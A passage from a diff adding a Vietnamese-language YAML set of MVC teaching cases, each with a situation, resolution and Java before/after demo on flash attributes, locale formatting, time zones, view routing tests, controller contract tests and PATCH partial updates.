+                      throw new AssertionError("Flash attribute leaked into second GET (F5)!");
+                  }
+                  System.out.println("After PASS: 1st GET message='" + firstGet.renderedModel().get("successMessage")
+                          + "' | 2nd GET (F5) hasMessage=" + f5SecondGet.renderedModel().containsKey("successMessage"));
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcFlashAttributesRedirectDemo.java && java MvcFlashAttributesRedirectDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử hai phiên song song (`"SESS-A"` và `"SESS-B"`) để đảm bảo Flash attribute của người A không bao giờ hiển thị nhầm cho người B khi redirect đồng thời.
+            2. Thử lưu ID đối tượng mới tạo vào URL path (`/bookings/{id}`) thay vì Flash attribute cho dữ liệu chính, chỉ dùng Flash scope cho thông báo trạng thái ngắn hạn.
+        readmeRelated:
+          anchorList: []
+  - groupID: 4
+    groupName: "Ngữ cảnh Locale, Múi giờ, Điều hướng View và Kiểm thử MVC"
+    cases:
+      - index: 0
+        situation: "Một View hiển thị số tiền bằng chuỗi được controller định dạng sẵn theo locale mặc định của server; khách hàng ở nước khác hiểu sai dấu thập phân và dấu phân cách hàng nghìn. Nhóm cần đánh giá nơi nhận ngữ cảnh ngôn ngữ, biểu diễn số trong Model và trách nhiệm định dạng ở tầng trình bày."
+        resolve: "Giữ giá trị số tiền trong Model dưới dạng kiểu số chính xác (BigDecimal kèm mã tiền tệ hoặc đối tượng Money) thay vì chuỗi đã định dạng sẵn ở Controller. Xác định Locale người dùng tại ranh giới request (qua LocaleResolver từ hồ sơ người dùng, tham số ngôn ngữ hoặc header Accept-Language) và giao việc định dạng số/tiền tệ theo locale đó cho tầng View hoặc formatter trình bày."
+        knowledge: "Model phải lưu trữ và vận chuyển dữ liệu có cấu trúc chuẩn hóa, độc lập với cách biểu diễn theo vùng miền. Trong MVC, tầng điều phối xác định ngữ cảnh Locale của request, còn tầng View chịu trách nhiệm định dạng hiển thị (quốc tế hóa và bản địa hóa) để đảm bảo cùng một giá trị số trong Model hiển thị chính xác theo quy ước từng khu vực mà không sai lệch tính toán."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller chuyển `BigDecimal` thành `String` quá sớm bằng `Locale.getDefault()` của máy chủ (`en_US`: `"1,234.50"`), vừa đánh mất kiểu dữ liệu số trong Model vừa bỏ qua `Locale` của người dùng thực tế (`de_DE` dùng dấu `,` làm thập phân và `.` cho hàng nghìn).
+          - **Input gây hiểu nhầm nghiêm trọng:** Giá trị `1234.50 EUR` hiển thị cho khách ở Đức dưới dạng `"1,234.50 EUR"` hoặc `"1.234"` khi bị parse ngược lại dễ gây hiểu nhầm hàng nghìn thành thập phân (lệch 1000 lần).
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+          import java.text.NumberFormat;
+          import java.util.*;
+
+          public class MvcLocaleViewFormattingDemo {
+
+              record Money(BigDecimal amount, Currency currency) {}
+
+              // ===== BEFORE: Controller format san thanh String theo Locale server =====
+              static String legacyControllerPrepareDisplay(BigDecimal amount) {
+                  // Dung Locale.US mac dinh cua server -> khong con la kieu so trong Model
+                  return NumberFormat.getNumberInstance(Locale.US).format(amount);
+              }
+
+              // ===== AFTER: Model giu BigDecimal + Currency; Resolver lay Locale; View format theo Locale =====
+              record InvoiceViewModel(Money total, Locale userLocale) {}
+
+              static Locale resolveLocale(String acceptLanguageHeader) {
+                  if (acceptLanguageHeader == null || acceptLanguageHeader.isBlank()) {
+                      return Locale.US;
+                  }
+                  return Locale.forLanguageTag(acceptLanguageHeader.split(",")[0].trim());
+              }
+
+              static InvoiceViewModel controllerHandle(BigDecimal amount, String currencyCode, String acceptLanguage) {
+                  Money modelMoney = new Money(amount, Currency.getInstance(currencyCode));
+                  Locale resolvedLocale = resolveLocale(acceptLanguage);
+                  return new InvoiceViewModel(modelMoney, resolvedLocale);
+              }
+
+              static String renderAmountInView(InvoiceViewModel vm) {
+                  NumberFormat nf = NumberFormat.getCurrencyInstance(vm.userLocale());
+                  nf.setCurrency(vm.total().currency());
+                  return nf.format(vm.total().amount());
+              }
+
+              public static void main(String[] args) {
+                  BigDecimal rawAmount = new BigDecimal("1234.50");
+
+                  String legacy = legacyControllerPrepareDisplay(rawAmount);
+                  if (!"1,234.5".equals(legacy)) {
+                      throw new AssertionError("Unexpected US formatted legacy value: " + legacy);
+                  }
+
+                  InvoiceViewModel usVm = controllerHandle(rawAmount, "USD", "en-US");
+                  InvoiceViewModel deVm = controllerHandle(rawAmount, "EUR", "de-DE");
+
+                  // Model van giu chinh xac BigDecimal doc lap voi cach trinh bay
+                  if (!usVm.total().amount().equals(deVm.total().amount())) {
+                      throw new AssertionError("Model numeric value must be locale-independent!");
+                  }
+
+                  String usRendered = renderAmountInView(usVm);
+                  String deRendered = renderAmountInView(deVm);
+                  // en-US dung dau '.' thap phan; de-DE dung dau ',' thap phan
+                  if (!usRendered.contains("1,234.50") || !deRendered.contains("1.234,50")) {
+                      throw new AssertionError("View formatting mismatch: US=" + usRendered + " | DE=" + deRendered);
+                  }
+                  System.out.println("After PASS: US View='" + usRendered + "' | DE View='" + deRendered + "'");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcLocaleViewFormattingDemo.java && java MvcLocaleViewFormattingDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử thêm `vi-VN` với tiền tệ `"VND"` để kiểm tra số tiền không phần thập phân và ký hiệu tiền tệ theo locale Việt Nam.
+            2. Thử gửi `Accept-Language: ""` hoặc tag không hợp lệ để đảm bảo `LocaleResolver` fallback an toàn về locale mặc định mà không ném ngoại lệ.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một form đặt lịch có ô chọn ngày theo múi giờ người dùng; controller chuyển thẳng chuỗi sang LocalDateTime mặc định của server, khiến lịch hẹn ở nước khác lệch vài giờ. Người học cần phân tích dữ liệu thời gian trong hợp đồng request, chuyển đổi cho Model và phản hồi hiển thị phù hợp."
+        resolve: "Yêu cầu hợp đồng request mang theo thông tin múi giờ tường minh (như chuỗi ISO-8601 có offset OffsetDateTime/ZonedDateTime, hoặc cặp LocalDateTime kèm ZoneId từ cấu hình người dùng). Tại biên chuyển đổi sang Model, quy đổi thời điểm về mốc thời gian chuẩn (Instant hoặc UTC) để lưu trữ và so sánh nhất quán; khi render lại View, chuyển đổi ngược từ Instant sang múi giờ của người dùng hiện tại kèm ký hiệu múi giờ rõ ràng."
+        knowledge: "LocalDateTime không mang thông tin múi giờ nên không biểu diễn một thời điểm duy nhất trên dòng thời gian toàn cầu; việc chuyển đổi dựa vào múi giờ mặc định của máy chủ gây lệch dữ liệu khi người dùng ở múi giờ khác. Trong MVC, dữ liệu thời điểm trong Model nên thống nhất theo UTC/Instant, còn việc diễn giải đầu vào và định dạng đầu ra theo múi giờ địa phương thuộc hợp đồng biên request và tầng View."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** `LocalDateTime` không chứa múi giờ (`ZoneOffset`/`ZoneId`). Controller nhận chuỗi `"2026-12-01T09:00"` từ người dùng ở Tokyo (`UTC+9`), bỏ qua múi giờ rồi lưu/hiểu ngầm theo múi giờ của server (`UTC+0` hoặc `UTC+7`).
+          - **Input gây lệch lịch hẹn:** Khách ở Tokyo (`Asia/Tokyo`, `+09:00`) đặt lịch `09:00` sáng -> nếu server chạy ở `UTC` lưu thành `09:00Z`, thực tế lại tương ứng `18:00` giờ Tokyo (lệch hẳn 9 tiếng!).
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.time.*;
+          import java.time.format.DateTimeFormatter;
+
+          public class MvcTimezoneInstantBoundaryDemo {
+
+              // ===== BEFORE: Parse LocalDateTime khong co Zone -> phu thuoc timezone cua server =====
+              static Instant legacyUnsafeParse(String clientLocalDateTime, ZoneId serverDefaultZone) {
+                  LocalDateTime ldt = LocalDateTime.parse(clientLocalDateTime);
+                  // Sai: dien giai gio cua khach Tokyo theo dong ho server UTC!
+                  return ldt.atZone(serverDefaultZone).toInstant();
+              }
+
+              // ===== AFTER: Hop dong request kem ZoneId/Offset -> quy doi ve Instant trong Model -> render theo Zone nguoi xem =====
+              static Instant parseToUtcInstant(String localDateTimeStr, ZoneId clientZone) {
+                  LocalDateTime local = LocalDateTime.parse(localDateTimeStr);
+                  return local.atZone(clientZone).toInstant();
+              }
+
+              static Instant parseIsoOffsetToInstant(String iso8601WithOffset) {
+                  return OffsetDateTime.parse(iso8601WithOffset).toInstant();
+              }
+
+              static String formatForUserView(Instant storedInstant, ZoneId viewerZone) {
+                  return DateTimeFormatter.ofPattern("yyyy-MM-dd HH:mm z")
+                          .withZone(viewerZone)
+                          .format(storedInstant);
+              }
+
+              public static void main(String[] args) {
+                  String inputTime = "2026-12-01T09:00"; // 09:00 tai Tokyo (+09:00)
+                  ZoneId serverZone = ZoneOffset.UTC;
+                  ZoneId tokyoZone = ZoneId.of("Asia/Tokyo");
+                  ZoneId hanoiZone = ZoneId.of("Asia/Ho_Chi_Minh");
+
+                  // Before: Server UTC hieu nham thanh 09:00 UTC thay vi 00:00 UTC!
+                  Instant wrongInstant = legacyUnsafeParse(inputTime, serverZone);
+                  if (!wrongInstant.equals(Instant.parse("2026-12-01T09:00:00Z"))) {
+                      throw new AssertionError("Expected legacy to misinterpret as 09:00Z");
+                  }
+
+                  // After: Quy doi dung 09:00 Tokyo -> 00:00Z trong Model
+                  Instant correctInstant = parseToUtcInstant(inputTime, tokyoZone);
+                  Instant fromIso = parseIsoOffsetToInstant("2026-12-01T09:00:00+09:00");
+                  if (!correctInstant.equals(Instant.parse("2026-12-01T00:00:00Z"))
+                          || !correctInstant.equals(fromIso)) {
+                      throw new AssertionError("UTC Instant conversion failed: " + correctInstant);
+                  }
+
+                  // View hien thi lai dung gio dia phuong cho tung nguoi xem
+                  String tokyoView = formatForUserView(correctInstant, tokyoZone);
+                  String hanoiView = formatForUserView(correctInstant, hanoiZone); // UTC+7 => 07:00
+                  if (!tokyoView.startsWith("2026-12-01 09:00") || !hanoiView.startsWith("2026-12-01 07:00")) {
+                      throw new AssertionError("Viewer localization wrong: " + tokyoView + " | " + hanoiView);
+                  }
+                  System.out.println("Model Instant=" + correctInstant
+                          + " | Tokyo View=" + tokyoView + " | Hanoi View=" + hanoiView);
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcTimezoneInstantBoundaryDemo.java && java MvcTimezoneInstantBoundaryDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử ngày chuyển giờ mùa hè (DST) ở `America/New_York` (ví dụ tháng 3 hoặc tháng 11) để kiểm chứng tại sao phải lưu `ZoneId` + chuyển qua `Instant` thay vì cộng trừ offset cố định.
+            2. Thử từ chối chuỗi không có offset trên API JSON bằng cách ép kiểu `OffsetDateTime`/`Instant` ngay ở DTO deserialization.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một controller trả về tên View theo trạng thái đơn hàng, nhưng sau khi đổi tên template, một nhánh hiếm gặp trả đến tên view không tồn tại và lỗi chỉ xuất hiện khi đơn bị hủy. Đội QA cần xác định tập trạng thái cần kiểm tra và cách xác minh điều hướng hoặc render ở lớp MVC."
+        resolve: "Lập ma trận bao phủ toàn bộ các trạng thái đơn hàng có thể dẫn tới nhánh điều hướng khác nhau (bao gồm nhánh hiếm gặp như đã hủy, hết hạn, hoàn tiền) để viết kiểm thử tự động tầng MVC. Dùng kiểm thử MockMvc kết hợp ViewResolver thực hoặc kiểm thử tích hợp để xác minh cả tên view/đường dẫn trả về lẫn khả năng render template thực tế không phát sinh lỗi thiếu template hay thiếu biến Model."
+        knowledge: "Trong MVC, trả về tên View dạng chuỗi lỏng lẻo không được trình biên dịch kiểm tra lúc compile-time nên rất dễ gãy khi đổi tên file giao diện. Kiểm thử tầng Web/MVC cần kiểm tra đầy đủ bảng quyết định (decision table) theo mọi nhánh trạng thái của Model và xác nhận hợp đồng kết nối giữa tên view từ Controller với template tồn tại ở tầng View."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller ánh xạ `OrderStatus` sang tên template dưới dạng **String lỏng lẻo** (không được trình biên dịch kiểm tra khi đổi tên file template), đồng thời bộ test chỉ kiểm thử các nhánh phổ biến (`CREATED`, `PAID`) mà bỏ sót nhánh hiếm gặp (`CANCELLED`, `REFUNDED`, `EXPIRED`).
+          - **Tình huống nổ lỗi production:** Khi đổi tên `order/cancelled-detail.html` thành `order/cancelled.html`, ứng dụng build vẫn xanh; tới khi có khách hủy đơn thật, `ViewResolver` tìm không thấy `"order/cancelled-detail"` và trả HTTP 500 `TemplateInputException`.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+
+          public class MvcViewRoutingDecisionMatrixTestDemo {
+
+              enum OrderStatus { CREATED, PAID, CANCELLED, REFUNDED, EXPIRED }
+
+              // ===== BEFORE: Chuoi view nam roi rac, thieu bao phu trang thai hiem =====
+              static String legacyResolveView(OrderStatus status) {
+                  if (status == OrderStatus.CREATED) return "order/pending";
+                  if (status == OrderStatus.PAID) return "order/paid";
+                  if (status == OrderStatus.CANCELLED) return "order/cancelled-old-name"; // Ten cu da bi xoa!
+                  return "order/detail";
+              }
+
+              // ===== AFTER: Dinh nghia hop dong View Name tap trung + Test ma tran toan bo enum =====
+              enum ViewTemplate {
+                  ORDER_PENDING("order/pending"),
+                  ORDER_PAID("order/paid"),
+                  ORDER_CANCELLED("order/cancelled"),
+                  ORDER_REFUNDED("order/refunded"),
+                  ORDER_EXPIRED("order/expired");
+
+                  final String path;
+                  ViewTemplate(String path) { this.path = path; }
+              }
+
+              static ViewTemplate routeByStatus(OrderStatus status) {
+                  return switch (status) {
+                      case CREATED -> ViewTemplate.ORDER_PENDING;
+                      case PAID -> ViewTemplate.ORDER_PAID;
+                      case CANCELLED -> ViewTemplate.ORDER_CANCELLED;
+                      case REFUNDED -> ViewTemplate.ORDER_REFUNDED;
+                      case EXPIRED -> ViewTemplate.ORDER_EXPIRED;
+                  };
+              }
+
+              // Gia lap ViewResolver kiem tra template co thuc su ton tai va render duoc khong
+              static String renderWithViewResolver(Set<String> availableTemplates, ViewTemplate template, Map<String, Object> model) {
+                  if (!availableTemplates.contains(template.path)) {
+                      throw new IllegalStateException("Missing template: " + template.path);
+                  }
+                  if (!model.containsKey("orderId")) {
+                      throw new IllegalStateException("Missing required model attribute 'orderId' for " + template.path);
+                  }
+                  return "RENDERED:" + template.path;
+              }
+
+              public static void main(String[] args) {
+                  Set<String> deployedTemplates = Set.of(
+                          "order/pending", "order/paid", "order/cancelled", "order/refunded", "order/expired"
+                  );
+
+                  // Before: nhanh CANCELLED chi no loi khi chay vao nhanh hiem
+                  String brokenView = legacyResolveView(OrderStatus.CANCELLED);
+                  if (deployedTemplates.contains(brokenView)) {
+                      throw new AssertionError("Before should demonstrate missing template on CANCELLED");
+                  }
+
+                  // After: Decision Table QA quet 100% moi gia tri OrderStatus + kiem tra ViewResolver
+                  Map<String, Object> model = Map.of("orderId", "ORD-77");
+                  for (OrderStatus status : OrderStatus.values()) {
+                      ViewTemplate vt = routeByStatus(status);
+                      String rendered = renderWithViewResolver(deployedTemplates, vt, model);
+                      if (!rendered.startsWith("RENDERED:")) {
+                          throw new AssertionError("Failed rendering for status " + status);
+                      }
+                  }
+                  System.out.println("After PASS: All " + OrderStatus.values().length
+                          + " OrderStatus branches verified against ViewResolver templates.");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcViewRoutingDecisionMatrixTestDemo.java && java MvcViewRoutingDecisionMatrixTestDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thêm trạng thái mới `ON_HOLD` vào `OrderStatus`: `switch` biểu thức của Java lập tức báo lỗi **lúc biên dịch** nếu quên ánh xạ nhánh mới thay vì đợi nổ lỗi trên production.
+            2. Thử xóa `"order/expired"` khỏi `deployedTemplates` để thấy vòng test ma trận phát hiện ngay template thiếu trước khi phát hành.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một dự án kiểm thử Controller bằng JUnit và MockMvc nhưng tất cả service đều được mock để trả về dữ liệu hoàn hảo; test chỉ xác nhận status 200 nên không phát hiện trường thông báo lỗi và dữ liệu Model bị thiếu khi validation thất bại. Người học cần thiết kế phạm vi kiểm tra binding, Model và View theo hành vi request."
+        resolve: "Mở rộng bộ kiểm thử MockMvc theo từng kịch bản đầu vào hợp lệ lẫn bất hợp lệ (thiếu trường bắt buộc, sai định dạng, vượt biên độ, sai kiểu dữ liệu). Với mỗi kịch bản lỗi, xác minh cụ thể HTTP status, model().attributeHasFieldErrors(...), sự tồn tại của dữ liệu người dùng nhập được giữ lại trong Model, tên View hoặc redirect trả về, đồng thời xác nhận Service không bị gọi sai khi validation thất bại (hoặc kiểm tra luồng xử lý ngoại lệ từ Service)."
+        knowledge: "Kiểm thử Controller chỉ kiểm tra status 200 trên kịch bản lý tưởng (happy path) bỏ qua trách nhiệm cốt lõi của Controller là binding, validation, ánh xạ lỗi và chuẩn bị Model cho View. Phạm vi kiểm thử MVC hiệu quả phải kiểm chứng hợp đồng HTTP, trạng thái lỗi của BindingResult, thuộc tính Model và điều hướng View trên cả luồng thành công lẫn luồng lỗi."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Test Controller chỉ mock service trả về kết quả hoàn hảo và chỉ assert `status == 200` (happy-path bias). Nó bỏ qua hoàn toàn các trách nhiệm chính của Controller: **data binding, validation, giữ dữ liệu Model, gắn field error và chặn gọi xuống Service khi dữ liệu hỏng**.
+          - **Lỗi bị lọt qua test:** Một bug khiến Controller vẫn gọi `service.save(...)` dù `BindingResult` có lỗi, hoặc quên nhét `errors` vào Model khi trả về `200` trang form -> test cũ vẫn XANH nhưng giao diện thực không hiện thông báo lỗi và lưu dữ liệu sai xuống Service!
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+          import java.util.concurrent.atomic.AtomicInteger;
+
+          public class MvcControllerContractTestingDemo {
+
+              record RegistrationInput(String username, String ageRaw) {}
+              record MvcResponse(int status, String viewName, Map<String, Object> model, Map<String, String> fieldErrors) {}
+
+              interface UserService {
+                  void register(String username, int age);
+              }
+
+              static class BuggyRegistrationController {
+                  private final UserService service;
+                  BuggyRegistrationController(UserService service) { this.service = service; }
+
+                  // Bug: khong tra fieldErrors vao Model va van goi service khi age <= 0!
+                  MvcResponse submit(RegistrationInput input) {
+                      int age = Integer.parseInt(input.ageRaw());
+                      service.register(input.username(), age);
+                      return new MvcResponse(200, "register/form", Map.of(), Map.of());
+                  }
+              }
+
+              static class ProperRegistrationController {
+                  private final UserService service;
+                  ProperRegistrationController(UserService service) { this.service = service; }
+
+                  MvcResponse submit(RegistrationInput input) {
+                      Map<String, String> fieldErrors = new LinkedHashMap<>();
+                      if (input.username() == null || input.username().isBlank()) {
+                          fieldErrors.put("username", "Username is required");
+                      }
+                      Integer parsedAge = null;
+                      try {
+                          parsedAge = Integer.parseInt(input.ageRaw());
+                          if (parsedAge < 18) fieldErrors.put("age", "Must be at least 18");
+                      } catch (NumberFormatException ex) {
+                          fieldErrors.put("age", "Age must be a valid integer");
+                      }
+
+                      if (!fieldErrors.isEmpty()) {
+                          // Giu lai input trong Model + fieldErrors + KHONG goi service
+                          return new MvcResponse(400, "register/form",
+                                  Map.of("form", input), fieldErrors);
+                      }
+                      service.register(input.username(), parsedAge);
+                      return new MvcResponse(303, "redirect:/register/success", Map.of(), Map.of());
+                  }
+              }
+
+              // Bo test kiem chung day du: HTTP status, View, Model attributes, FieldErrors & Service invocation count
+              static void verifyControllerContract(ProperRegistrationController ctrl, AtomicInteger serviceCalls) {
+                  // 1. Kich ban loi kieu du lieu & truong rong
+                  serviceCalls.set(0);
+                  MvcResponse badResp = ctrl.submit(new RegistrationInput("", "abc"));
+                  if (badResp.status() != 400 || !"register/form".equals(badResp.viewName())) {
+                      throw new AssertionError("Expected 400 + form view on invalid input");
+                  }
+                  if (!badResp.fieldErrors().containsKey("username") || !badResp.fieldErrors().containsKey("age")) {
+                      throw new AssertionError("Missing expected fieldErrors: " + badResp.fieldErrors());
+                  }
+                  if (!badResp.model().containsKey("form")) {
+                      throw new AssertionError("Form backing data missing from Model");
+                  }
+                  if (serviceCalls.get() != 0) {
+                      throw new AssertionError("Service MUST NOT be called when binding/validation fails!");
+                  }
+
+                  // 2. Kich ban hop le -> PRG redirect & Service duoc goi dung 1 lan
+                  serviceCalls.set(0);
+                  MvcResponse okResp = ctrl.submit(new RegistrationInput("alice", "22"));
+                  if (okResp.status() != 303 || !"redirect:/register/success".equals(okResp.viewName())
+                          || serviceCalls.get() != 1) {
+                      throw new AssertionError("Happy path contract mismatch: " + okResp);
+                  }
+              }
+
+              public static void main(String[] args) {
+                  AtomicInteger calls = new AtomicInteger(0);
+                  UserService spyService = (u, a) -> calls.incrementAndGet();
+
+                  // Happy-path test nong can se bo lot BuggyRegistrationController:
+                  MvcResponse shallowCheck = new BuggyRegistrationController(spyService)
+                          .submit(new RegistrationInput("alice", "15"));
+                  if (shallowCheck.status() == 200 && calls.get() == 1) {
+                      System.out.println("Before shallow test missed invalid age & missing errors (status=200, calls=1)");
+                  }
+
+                  // Full contract test cho ProperRegistrationController:
+                  verifyControllerContract(new ProperRegistrationController(spyService), calls);
+                  System.out.println("After PASS: Contract test verified status, view, model, fieldErrors, and service calls.");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcControllerContractTestingDemo.java && java MvcControllerContractTestingDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thêm kịch bản thứ 3: `Service` ném ngoại lệ nghiệp vụ `DuplicateUsernameException` -> xác minh Controller bắt ngoại lệ đó, gán lỗi vào trường `"username"` và trả về `409`/`400` cùng View form thay vì crash `500`.
+            2. Chạy `verifyControllerContract` cho một phiên bản sửa thiếu `model.put("form", input)` để thấy assertion bắt trúng ngay lỗi mất dữ liệu form.
+        readmeRelated:
+          anchorList: []
+  - groupID: 5
+    groupName: "Hợp đồng Cập nhật, Đồng bộ Trạng thái, Bất đồng bộ và Tái cấu trúc MVC"
+    cases:
+      - index: 0
+        situation: "Một ứng dụng web triển khai API cập nhật địa chỉ bằng PATCH nhưng controller mặc định gán null cho mọi trường không gửi; sau khi người dùng sửa số nhà, tên đường và thành phố đã lưu bị xóa. Nhóm cần xác định ngữ nghĩa hợp đồng request và ranh giới chuyển dữ liệu từ Controller vào Model hiện hữu."
+        resolve: "Phân biệt rõ ngữ nghĩa giữa PUT (thay thế toàn bộ tài nguyên) và PATCH (cập nhật từng phần). Với PATCH, thiết kế DTO hỗ trợ phân biệt 'trường không gửi trong request' với 'trường cố ý gửi giá trị rỗng/null' (như dùng wrapper kiểu Optional/JsonNullable hoặc kiểm tra tập trường hiện diện), sau đó truyền lệnh cập nhật có chọn lọc xuống Service để chỉ ghi đè các thuộc tính được gửi lên thực thể hiện hữu, đồng thời giữ nguyên validation trên toàn bộ thực thể sau khi hợp nhất."
+        knowledge: "Trong HTTP REST/MVC, phương thức PATCH mang ngữ nghĩa cập nhật cục bộ (partial update), khác với việc tạo mới hay thay thế toàn phần. Nếu Controller bind thẳng vào đối tượng mới với các trường mặc định là null rồi chép đè toàn bộ sang Model hiện có, dữ liệu cũ bị mất; ranh giới chuyển dữ liệu phải phân biệt trạng thái vắng mặt và trạng thái xóa giá trị."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller bind payload JSON `PATCH /users/1/address` vào một POJO thông thường rồi ghi đè toàn bộ các thuộc tính của POJO đó lên `AddressEntity` hiện có. Với POJO thông thường, cả trường **"không gửi trong JSON"** lẫn trường **"gửi `"apartment": null`"** đều có giá trị `null` giống hệt nhau.
+          - **Input gây mất dữ liệu:** Địa chỉ đang là `(street="Le Loi", city="HCMC", apt="A12")`. Client gửi `PATCH {"street": "Nguyen Hue"}` -> POJO bind ra `city = null, apt = null` và xóa sạch thành phố lẫn căn hộ đã lưu!
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+
+          public class MvcPatchPartialUpdateContractDemo {
+
+              record Address(String street, String city, String apartmentNote) {
+                  Address {
+                      if (street == null || street.isBlank() || city == null || city.isBlank()) {
+                          throw new IllegalArgumentException("Street and city are mandatory after merge");
+                      }
+                  }
+              }
+
+              // ===== BEFORE: Bind sang DTO co null mac dinh roi de toan bo =====
+              record UnsafePatchDto(String street, String city, String apartmentNote) {}
+
+              static Address legacyPatch(Address existing, UnsafePatchDto dto) {
+                  // Mat sach city cu thanh null -> no loi hoac ghi de du lieu sai!
+                  return new Address(dto.street(), dto.city(), dto.apartmentNote());
+              }
+
+              // ===== AFTER: Tri-state FieldPatch (Absent vs Explicit Null vs Present Value) =====
+              sealed interface FieldPatch<T> permits FieldPatch.Absent, FieldPatch.Value {
+                  record Absent<T>() implements FieldPatch<T> {}
+                  record Value<T>(T value) implements FieldPatch<T> {} // value co the la null neu co y xoa!
+
+                  static <T> FieldPatch<T> absent() { return new Absent<>(); }
+                  static <T> FieldPatch<T> of(T val) { return new Value<>(val); }
+              }
+
+              record AddressPatchCommand(
+                      FieldPatch<String> street,
+                      FieldPatch<String> city,
+                      FieldPatch<String> apartmentNote
+              ) {}
+
+              static AddressPatchCommand bindPatchFromJsonMap(Map<String, Object> jsonKeys) {
+                  FieldPatch<String> street = jsonKeys.containsKey("street")
+                          ? FieldPatch.of((String) jsonKeys.get("street")) : FieldPatch.absent();
+                  FieldPatch<String> city = jsonKeys.containsKey("city")
+                          ? FieldPatch.of((String) jsonKeys.get("city")) : FieldPatch.absent();
+                  FieldPatch<String> apt = jsonKeys.containsKey("apartmentNote")
+                          ? FieldPatch.of((String) jsonKeys.get("apartmentNote")) : FieldPatch.absent();
+                  return new AddressPatchCommand(street, city, apt);
+              }
+
+              static Address applyPatchSafely(Address existing, AddressPatchCommand cmd) {
+                  String nextStreet = (cmd.street() instanceof FieldPatch.Value<String> v) ? v.value() : existing.street();
+                  String nextCity = (cmd.city() instanceof FieldPatch.Value<String> v) ? v.value() : existing.city();
+                  String nextApt = (cmd.apartmentNote() instanceof FieldPatch.Value<String> v) ? v.value() : existing.apartmentNote();
+                  // Validation lai toan bo invariant cua Address sau khi merge
+                  return new Address(nextStreet, nextCity, nextApt);
+              }
+
+              public static void main(String[] args) {
+                  Address stored = new Address("Le Loi", "HCMC", "Floor 5");
+
+                  // 1. Client chi gui "street" va co y gui "apartmentNote": null de xoa ghi chu, khong gui "city"
+                  Map<String, Object> incomingJson = new HashMap<>();
+                  incomingJson.put("street", "Nguyen Hue");
+                  incomingJson.put("apartmentNote", null);
+
+                  // Before: fail vi city thanh null!
+                  boolean legacyFailed = false;
+                  try {
+                      legacyPatch(stored, new UnsafePatchDto("Nguyen Hue", null, null));
+                  } catch (IllegalArgumentException expected) {
+                      legacyFailed = true;
+                  }
+                  if (!legacyFailed) throw new AssertionError("Before should fail or overwrite city with null");
+
+                  // After: giu nguyen city="HCMC", cap nhat street="Nguyen Hue", va xoa apartmentNote thanh null
+                  AddressPatchCommand cmd = bindPatchFromJsonMap(incomingJson);
+                  Address updated = applyPatchSafely(stored, cmd);
+
+                  if (!"Nguyen Hue".equals(updated.street())
+                          || !"HCMC".equals(updated.city())
+                          || updated.apartmentNote() != null) {
+                      throw new AssertionError("PATCH merge incorrect: " + updated);
+                  }
+                  System.out.println("After PASS: merged address=" + updated);
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcPatchPartialUpdateContractDemo.java && java MvcPatchPartialUpdateContractDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử gửi `{"city": null}` trong JSON để xác nhận bước validation sau khi hợp nhất vẫn chặn việc xóa một trường bắt buộc (`city`).
+            2. Thử gửi payload rỗng `{}` để xác minh `applyPatchSafely` giữ nguyên 100% giá trị `stored` hiện có (idempotent).
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một trang tìm kiếm sản phẩm cho phép người dùng nhập bộ lọc bằng query parameter; View hiển thị giá trị bộ lọc cũ từ session ngay cả khi URL đã thay đổi, khiến người dùng tưởng kết quả không đúng. Đội phát triển cần phân tích nguồn trạng thái thực tế của request và dữ liệu View phải phản ánh ở mỗi lần render."
+        resolve: "Xóa bỏ việc đọc bộ lọc tìm kiếm từ session; lấy trực tiếp toàn bộ tham số lọc hiện hành từ query parameter của request (@ModelAttribute hoặc @RequestParam) làm nguồn chân lý duy nhất để truy vấn kết quả và gán lại chính đối tượng tiêu chí lọc đó vào Model cho View render. Nhờ vậy mỗi URL tìm kiếm có thể bookmark, chia sẻ hoặc dùng nút Back mà giao diện luôn khớp với kết quả hiển thị."
+        knowledge: "Truy vấn tìm kiếm và lọc dữ liệu là thao tác đọc an toàn (idempotent GET), trạng thái của nó phải thuộc về URL/query parameter của request thay vì lưu ngầm trong HTTP Session. Trong MVC, View ở mỗi lần render phải phản ánh đúng trạng thái của request hiện tại để đảm bảo tính đồng bộ giữa dữ liệu thực thi, thanh địa chỉ trình duyệt và giao diện."
+        answer: |
